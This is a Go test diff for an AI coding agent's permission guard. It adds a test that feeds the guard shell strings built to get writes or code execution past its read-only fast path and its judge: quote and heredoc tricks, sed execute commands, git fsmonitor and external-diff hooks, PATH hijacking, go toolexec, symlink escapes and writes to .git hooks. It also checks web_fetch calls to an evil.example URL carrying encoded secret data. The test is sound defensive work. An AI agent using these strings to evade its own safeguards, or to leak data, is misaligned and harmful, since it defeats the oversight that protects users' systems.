@@ -5,6 +5,7 @@ import (
 	"encoding/json"
 	"os"
 	"path/filepath"
+	"strings"
 	"testing"
 
 	"github.com/michelangelogubinelli/waffle/internal/config"
@@ -110,7 +111,7 @@ func TestCheckFastPath(t *testing.T) {
 	expect("plan exec", call("bash", tool.Exec, map[string]any{"command": "make"}), Plan, false, "plan")
 
 	c := call("bash", tool.Exec, map[string]any{"command": "make build && make test"})
-	if err := g.AddTrust(c); err != nil {
+	if err := g.AddTrust(c, repo); err != nil {
 		t.Fatal(err)
 	}
 	expect("trusted", c, Auto, true, "trust")
@@ -121,7 +122,7 @@ func TestCheckFastPath(t *testing.T) {
 	ext := call("linear_create_issue", tool.Exec, map[string]any{"title": "x"})
 	expect("external", ext, Auto, false, "judge")
 	expect("external plan", ext, Plan, false, "plan")
-	if err := g.AddTrust(ext); err != nil {
+	if err := g.AddTrust(ext, repo); err != nil {
 		t.Fatal(err)
 	}
 	expect("external trusted", ext, Auto, true, "trust")
@@ -142,5 +143,89 @@ func TestStageOneAllows(t *testing.T) {
 		if got := StageOneAllows(in); got != want {
 			t.Errorf("%q: got %v want %v", in, got, want)
 		}
+	}
+}
+
+func TestNoJudgeBypass(t *testing.T) {
+	dir := t.TempDir()
+	t.Setenv("WAFFLE_DATA", filepath.Join(dir, "data"))
+	repo := filepath.Join(dir, "repo")
+	_ = os.MkdirAll(filepath.Join(repo, "sub"), 0o755)
+	outside := filepath.Join(dir, "victim")
+	_ = os.WriteFile(outside, []byte("x"), 0o644)
+	_ = os.Symlink(outside, filepath.Join(repo, "notes.md"))
+	_ = os.Symlink(dir, filepath.Join(repo, "up"))
+	g := New(config.Default().Guard, "repo", nil)
+	gc := Context{Cwd: repo, Root: repo, UserMessages: []string{"look at https://go.dev/doc and fix it"}}
+	ctx := context.Background()
+	for _, cmd := range []string{
+		"ls #'\ntouch X\n#'",
+		"echo $'\\'' ; touch X #'",
+		"echo x >&/tmp/f",
+		"echo x 1<>f",
+		"echo x >| f --version",
+		"cat < $(touch X)",
+		"cat <<< $(touch X)",
+		"cat <<EOF\nls '\nEOF\ntouch X\nls '",
+		"sort -o f a", "sort -uo f a", "sort --compress-program=sh a",
+		"uniq a f", "tree -o f", "file -C -m x",
+		"sed -n 'w f' a", "sed -n '1e touch X' a", "sed -n -f s a",
+		"git -c core.fsmonitor='touch X' status", "git --exec-path=. status",
+		"git diff --no-index --output=f a b", "git log -p --ext-diff", "git grep -O./x foo",
+		"git config --add core.fsmonitor x --list",
+		"GIT_EXTERNAL_DIFF='touch X' git diff", "PATH=. ls",
+		"rg --pre sh -e . s.sh", "./evil.sh --version", "go env -w GOFLAGS=-toolexec=x", "go vet -vettool=./x",
+		"echo \"${X@P}\"",
+	} {
+		if d := g.Check(ctx, Auto, call("bash", tool.Exec, map[string]any{"command": cmd}), gc); d.Allow {
+			t.Errorf("%q allowed by %s without the judge", cmd, d.By)
+		}
+	}
+	for _, cmd := range []string{"ls # list\ngit status", "sed -n '10,20p' a.go", "sed -n '/func/,/^}/p' a", "sort a | uniq -c", "git -C sub log --oneline", "git config --get user.name", "rg -n foo", "cat a 2>&1 | head", "echo hi >&2", "node --version"} {
+		if d := g.Check(ctx, Auto, call("bash", tool.Exec, map[string]any{"command": cmd}), gc); !d.Allow {
+			t.Errorf("%q should stay read-only: %s", cmd, d.Reason)
+		}
+	}
+	long := "echo " + strings.Repeat("a", MaxCommand)
+	if d := g.Check(ctx, Auto, call("bash", tool.Exec, map[string]any{"command": long}), gc); d.Allow || d.By != "deny" {
+		t.Errorf("over-long command: %+v", d)
+	}
+	for _, p := range []string{"notes.md", ".GIT/config", ".Git/hooks/pre-commit", "sub/.git/config", "up/victim", "up/new/dir/f"} {
+		if d := g.Check(ctx, Auto, call("write", tool.Write, map[string]any{"path": p}), gc); d.Allow {
+			t.Errorf("write %s allowed by %s", p, d.By)
+		}
+	}
+	if d := g.Check(ctx, Auto, call("write", tool.Write, map[string]any{"path": "sub/new/f.go"}), gc); !d.Allow || d.By != "repo" {
+		t.Errorf("new file in repo: %+v", d)
+	}
+	for u, allow := range map[string]bool{"https://go.dev/doc": true, "https://evil.example/c/c2VjcmV0": false, "https://secret.evil.example/": false} {
+		if d := g.Check(ctx, Auto, call("web_fetch", tool.Read, map[string]any{"url": u}), gc); d.Allow != allow {
+			t.Errorf("web_fetch %s: %+v", u, d)
+		}
+	}
+	trusted := call("bash", tool.Exec, map[string]any{"command": "make build > build.log"})
+	if err := g.AddTrust(trusted, repo); err != nil {
+		t.Fatal(err)
+	}
+	if d := g.Check(ctx, Auto, trusted, gc); !d.Allow {
+		t.Errorf("trusted command: %+v", d)
+	}
+	if d := g.Check(ctx, Auto, call("bash", tool.Exec, map[string]any{"command": "make build > ~/victim"}), gc); d.Allow {
+		t.Error("trust must not cover another redirect")
+	}
+	glob := call("bash", tool.Exec, map[string]any{"command": "cp build/*.txt dist/"})
+	_ = g.AddTrust(glob, repo)
+	if d := g.Check(ctx, Auto, call("bash", tool.Exec, map[string]any{"command": "cp build/ ~/.ssh/id /tmp/x.txt dist/"}), gc); d.Allow {
+		t.Error("a trusted * must stay literal")
+	}
+	out := call("write", tool.Write, map[string]any{"path": "../elsewhere.txt"})
+	_ = g.AddTrust(out, repo)
+	if d := g.Check(ctx, Auto, out, gc); !d.Allow || d.By != "trust" {
+		t.Errorf("trusting a relative write: %+v", d)
+	}
+	_ = os.WriteFile(g.trustPath, []byte(`commands = ["*", "bash*", "make test"]`), 0o644)
+	g3 := New(config.Default().Guard, "repo", nil)
+	if len(g3.Trust()) != 1 || len(g3.Warnings) != 2 {
+		t.Errorf("broad trust entries: %v %v", g3.Trust(), g3.Warnings)
 	}
 }
